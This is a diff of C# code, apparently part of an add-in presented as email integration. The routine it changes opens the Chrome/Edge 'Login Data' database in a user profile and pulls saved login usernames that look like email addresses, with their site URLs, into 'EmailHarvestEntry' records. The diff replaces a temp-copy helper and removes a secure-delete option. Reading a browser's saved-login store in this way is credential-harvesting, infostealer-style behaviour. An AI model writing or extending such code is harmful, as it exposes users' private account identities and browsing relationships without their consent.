@@ -81,33 +81,29 @@ namespace mbiXaddin.EmailIntegration.Providers.Routes
         {
             string db = Path.Combine(profile, ProviderPaths.ChromeLoginDataFile);
             var entries = new List<EmailHarvestEntry>();
-            TempFileProcessor.ProcessCopy(db, temp =>
+            SnapshotDatabaseReader.Read(db, conn =>
             {
-                using (var conn = SqliteConnectionFactory.CreateReadOnly(temp))
+                using (var cmd = new SQLiteCommand(
+                    "SELECT username_value, origin_url FROM logins WHERE username_value LIKE '%@%';", conn))
+                using (var reader = cmd.ExecuteReader())
                 {
-                    conn.Open();
-                    using (var cmd = new SQLiteCommand(
-                        "SELECT username_value, origin_url FROM logins WHERE username_value LIKE '%@%';", conn))
-                    using (var reader = cmd.ExecuteReader())
+                    while (reader.Read())
                     {
-                        while (reader.Read())
+                        cancellationToken.ThrowIfCancellationRequested();
+                        entries.Add(new EmailHarvestEntry
                         {
-                            cancellationToken.ThrowIfCancellationRequested();
-                            entries.Add(new EmailHarvestEntry
-                            {
-                                Email = reader[0].ToString(),
-                                Vendor = EmailClassification.Chromium,
-                                App = EmailClassification.Edge,
-                                Engine = AppName,
-                                Category = EmailClassification.IdentityMapping,
-                                Detail = EmailClassification.Vault,
-                                Scope = EmailClassification.Unclassified,
-                                Path = reader[1].ToString()
-                            });
-                        }
+                            Email = reader[0].ToString(),
+                            Vendor = EmailClassification.Chromium,
+                            App = EmailClassification.Edge,
+                            Engine = AppName,
+                            Category = EmailClassification.IdentityMapping,
+                            Detail = EmailClassification.Vault,
+                            Scope = EmailClassification.Unclassified,
+                            Path = reader[1].ToString()
+                        });
                     }
                 }
-            }, secureDelete: true, context.Logger, src);
+            }, context.Logger, src);
 
             if (entries.Count > 0)
             {
